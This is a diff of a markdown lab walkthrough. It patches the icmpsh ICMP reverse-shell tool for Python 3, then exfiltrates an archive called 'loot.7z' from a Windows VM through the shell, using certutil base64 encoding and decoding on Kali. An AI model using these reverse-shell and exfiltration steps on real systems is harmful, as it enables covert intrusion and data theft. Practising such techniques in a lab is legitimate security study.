@@ -563,6 +563,7 @@ nano ~/icmpsh/icmpsh_m.py
 ```
 
 * Find line 40:
+* Line looks like:
 ```
 if subprocess.mswindows:
 ```
@@ -572,6 +573,32 @@ if subprocess.mswindows:
 ```
 if sys.platform == "win32":
 ```
+
+* Find line 103:
+* Line looks like:
+```
+sys.stdout.write(data)
+```
+
+* Change it to:
+
+```
+sys.stdout.write(data.decode())
+```
+
+
+* Find line 119:
+* Line looks like:
+```
+icmp.contains(ImpactPacket.Data(cmd))
+```
+
+* Change it to:
+
+```
+icmp.contains(ImpactPacket.Data(cmd.encode()))
+```
+
 
 * Output Screenshot:
 <img width="1418" height="886" alt="image" src="https://github.com/user-attachments/assets/31184277-e02f-4e36-8c7e-e4f1ad96bc1c" />
@@ -597,14 +624,17 @@ ls ~/icmpsh
 icmpsh.exe -t 10.0.17.25
 ```
 
-12. Exfiltrate the archive (base64 bridge) (via icmpsh shell on Windows VM)
+12. Exfiltrate the archive (base64 bridge) (via icmpsh shell on Kali vm)
 * Produce single-line base64 with PowerShell and capture it:
 ```
-powershell -c "[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\lab\loot.7z'))"
+certutil -encode C:\lab\loot.7z C:\lab\loot.b64
+```
+```
+type C:\lab\loot.b64
 ```
 
-13. Copy the one long string to Kali and decode the same way (base64 -d)
-14. On Kali create `loot.b64`
+13. Select and copy all the base64 lines
+14. In new Kali terminal create `loot.b64`
 ```
 nano loot.b64
 ```
@@ -625,3 +655,5 @@ base64 -d loot.b64 > loot.7z
 ```
 ls -l
 ```
+
+### Method 1 Video: [Method 1 Proof Video](https://share.icloud.com/photos/0ecx0Ryz8zt4GVvKFqZuMvWiw)
